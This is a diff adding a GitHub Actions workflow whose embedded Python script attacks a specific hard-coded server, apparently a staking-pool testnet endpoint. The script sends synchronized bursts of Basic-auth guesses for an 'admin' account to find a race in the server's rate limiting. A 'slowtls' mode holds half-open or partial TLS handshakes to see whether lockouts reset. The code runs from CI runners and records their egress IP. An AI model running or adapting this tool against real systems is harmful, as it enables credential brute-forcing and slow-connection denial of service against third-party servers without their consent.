@@ -1,0 +1,210 @@
+name: probe
+on:
+  workflow_dispatch:
+    inputs:
+      host:
+        description: target ipv4
+        required: true
+        default: "152.228.130.137"
+      sni:
+        description: tls sni
+        required: true
+        default: "sozu-testnet.hermes-stakepool.de"
+      hosthdr:
+        description: http host
+        required: true
+        default: "sozu-testnet.hermes-stakepool.de"
+      port:
+        description: tcp port
+        required: true
+        default: "7373"
+      path:
+        description: http path
+        required: true
+        default: "/api/version"
+      cases:
+        description: json list of {tag, mode, n, lens or pwlen, delay_ms, minimal, hold_s}
+        required: true
+      par:
+        description: max parallel jobs
+        required: false
+        default: "10"
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    strategy:
+      fail-fast: false
+      max-parallel: ${{ fromJSON(inputs.par) }}
+      matrix:
+        case: ${{ fromJSON(inputs.cases) }}
+    steps:
+      - name: probe
+        env:
+          T_HOST: ${{ inputs.host }}
+          T_SNI: ${{ inputs.sni }}
+          T_HDR: ${{ inputs.hosthdr }}
+          T_PORT: ${{ inputs.port }}
+          T_PATH: ${{ inputs.path }}
+          T_CASE: ${{ toJSON(matrix.case) }}
+        run: |
+          set -e
+          echo "RUNNER_EGRESS_IP=$(curl -s -m 10 https://api.ipify.org || echo unknown)"
+          python3 - <<'PY'
+          import base64, json, os, socket, ssl, threading, time, random, string
+
+          HOST = os.environ["T_HOST"]; SNI = os.environ["T_SNI"]; HDR = os.environ["T_HDR"]
+          PORT = int(os.environ["T_PORT"]); PATHX = os.environ["T_PATH"]
+          C = json.loads(os.environ["T_CASE"])
+          TAG = C.get("tag", ""); MODE = C.get("mode", "burst")
+          N = int(C.get("n", 8))
+          DELAY = float(C.get("delay_ms", 0)) / 1000.0
+          MINIMAL = bool(C.get("minimal", False))
+          LENS = C.get("lens") or [int(C.get("pwlen", 12))] * N
+          UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+
+          def open_conn():
+              ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_CLIENT)
+              ctx.check_hostname = False
+              ctx.verify_mode = ssl.CERT_NONE
+              raw = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+              raw.settimeout(15)
+              raw.connect((HOST, PORT))
+              s = ctx.wrap_socket(raw, server_hostname=SNI)
+              s.settimeout(15)
+              return s
+
+          def read_reply(s):
+              data = b""
+              try:
+                  while True:
+                      c = s.recv(65536)
+                      if not c:
+                          break
+                      data += c
+              except Exception:
+                  pass
+              head, _, body = data.partition(b"\r\n\r\n")
+              hl = head.decode("latin1", "replace").split("\r\n")
+              parts = hl[0].split(" ")
+              code = parts[1] if len(parts) > 1 else hl[0]
+              ra = ""
+              for ln in hl[1:]:
+                  if ln.lower().startswith("retry-after:"):
+                      ra = ln.split(":", 1)[1].strip()
+              return code, ra, body[:80].decode("utf-8", "replace"), data
+
+          def noauth_once(pw=None, minimal=False):
+              s = open_conn()
+              if pw is None:
+                  req = "GET " + PATHX + " HTTP/1.1\r\nHost: " + HDR + "\r\nConnection: close\r\n\r\n"
+              else:
+                  tok = base64.b64encode(("admin:" + pw).encode()).decode()
+                  req = ("GET " + PATHX + " HTTP/1.1\r\nHost: " + HDR + ":" + str(PORT) + "\r\nAuthorization: Basic " + tok + "\r\nConnection: close\r\n\r\n")
+              s.sendall(req.encode())
+              code, ra, body, _ = read_reply(s)
+              try: s.close()
+              except Exception: pass
+              return code, ra, body
+
+          def randpw(n, rnd):
+              return "".join(rnd.choice(string.ascii_letters) for _ in range(n))
+
+          if MODE == "slowtls":
+              rnd = random.Random(os.urandom(16))
+              kind = C.get("kind", "tcp")      # tcp | partial
+              hold = float(C.get("hold_s", 135))
+              log = {"tag": TAG, "mode": MODE, "kind": kind, "hold_s": hold}
+              p = noauth_once(); log["pre"] = p[0]
+              tries = []
+              for i in range(3):
+                  c, ra, _ = noauth_once(pw=randpw(12, rnd))
+                  tries.append([c, ra])
+                  if c in ("429", "200"):
+                      break
+              log["burn"] = tries
+              p = noauth_once(); log["post_burn"] = [p[0], p[1]]
+              # slow connection: TCP connect, never complete TLS handshake
+              raw = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+              raw.settimeout(10)
+              raw.connect((HOST, PORT))
+              if kind == "partial":
+                  # TLS record header claiming 200 bytes of handshake, send only 10
+                  raw.sendall(bytes([0x16, 0x03, 0x01, 0x00, 0xc8]) + os.urandom(10))
+              t0 = time.time()
+              print("SLOW_OPEN " + json.dumps(log), flush=True)
+              time.sleep(hold)
+              tslow = time.time() - t0
+              try: raw.close()
+              except Exception: pass
+              p = noauth_once(); log["after_slow"] = [p[0], p[1], round(tslow, 1)]
+              time.sleep(2)
+              p = noauth_once(); log["after_slow2"] = [p[0], p[1]]
+              print("SLOW_DONE " + json.dumps(log), flush=True)
+              raise SystemExit(0)
+
+          # ---- burst mode ----
+          pre = {"code": "ERR"}
+          try:
+              c0, ra0, b0, _ = (lambda s: (None,)) if False else (None, None, None, None)
+              s0 = open_conn()
+              s0.sendall(("GET " + PATHX + " HTTP/1.1\r\nHost: " + HDR + "\r\nConnection: close\r\n\r\n").encode())
+              c0, ra0, b0, _ = read_reply(s0)
+              pre = {"code": c0, "ra": ra0}
+              s0.close()
+          except Exception as e:
+              pre = {"code": "ERR", "err": type(e).__name__ + ":" + str(e)[:100]}
+          print("PRECHECK " + json.dumps({"tag": TAG, "pre": pre}), flush=True)
+          if pre.get("code") not in ("401",):
+              print("PROBE " + json.dumps({"tag": TAG, "skipped": True, "pre": pre}), flush=True)
+              raise SystemExit(0)
+
+          conns = [None] * N
+          for i in range(N):
+              try:
+                  conns[i] = open_conn()
+              except Exception as e:
+                  conns[i] = None
+          if DELAY > 0:
+              time.sleep(DELAY)
+
+          res = [None] * N
+          barrier = threading.Barrier(N)
+
+          def worker(i):
+              s = conns[i]
+              if s is None:
+                  res[i] = {"i": i, "code": "CONNERR"}
+                  barrier.wait()
+                  return
+              rnd = random.Random(os.urandom(16))
+              pw = "".join(rnd.choice(string.ascii_letters) for _ in range(LENS[i]))
+              tok = base64.b64encode(("admin:" + pw).encode()).decode()
+              if MINIMAL:
+                  req = ("GET " + PATHX + " HTTP/1.1\r\nHost: " + HDR + "\r\nAuthorization: Basic " + tok + "\r\nConnection: close\r\n\r\n")
+              else:
+                  req = ("GET " + PATHX + " HTTP/1.1\r\nHost: " + HDR + ":" + str(PORT) + "\r\nUser-Agent: " + UA + "\r\nAccept: */*\r\nAuthorization: Basic " + tok + "\r\nConnection: close\r\n\r\n")
+              barrier.wait()
+              t0 = time.time()
+              try:
+                  s.sendall(req.encode())
+                  code, ra, body, _ = read_reply(s)
+                  res[i] = {"i": i, "code": code, "ra": ra, "dt_ms": round((time.time() - t0) * 1000, 1), "pwlen": LENS[i]}
+              except Exception as e:
+                  res[i] = {"i": i, "code": "ERR", "err": type(e).__name__ + ":" + str(e)[:100], "pwlen": LENS[i]}
+              try:
+                  s.close()
+              except Exception:
+                  pass
+
+          ths = [threading.Thread(target=worker, args=(i,)) for i in range(N)]
+          for t in ths: t.start()
+          for t in ths: t.join()
+          codes = [r.get("code") for r in res if r]
+          summary = {"tag": TAG, "n": N, "lens0": LENS[0], "delay_ms": C.get("delay_ms", 0), "minimal": MINIMAL,
+                     "pre": pre.get("code"), "codes": codes,
+                     "n401": codes.count("401"), "n429": codes.count("429"),
+                     "ra_set": sorted(set(r.get("ra", "") for r in res if r and r.get("code") == "429")),
+                     "res": res}
+          print("PROBE " + json.dumps(summary), flush=True)
+          PY
